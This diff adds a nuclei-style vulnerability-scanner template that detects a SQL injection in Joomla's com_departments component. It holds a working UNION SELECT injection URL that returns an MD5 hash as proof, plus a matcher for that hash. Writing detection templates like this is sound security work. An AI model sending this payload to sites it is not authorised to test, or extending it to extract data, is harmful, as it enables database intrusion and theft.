@@ -1,0 +1,28 @@
+id: joomla-department-sqli
+name: Joomla `departments` - SQL Injection
+author: ritikchaddha
+severity: high
+description: Joomla! `com_departments` parameter contains a SQL injection vulnerability. An attacker can possibly obtain sensitive information from a database, modify data, and execute unauthorized administrative operations in the context of the affected site.
+tags:
+- joomla
+- sqli
+- vuln
+- nuclei
+references:
+- https://github.com/opensec-cn/kunpeng/blob/master/plugin/json/joomla_departments_sqli.json
+- https://github.com/w3bd0gs/cocoworker/blob/master/plugins/beebeeto/poc_2014_0170.py
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- method: GET
+  path:
+  - /index.php?option=com_departments&id=-1%20UNION%20SELECT%201,md5(999999999),3,4,5,6,7,8--
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    words:
+    - c8c605999f3d8352d7bb792cf3fdb25b
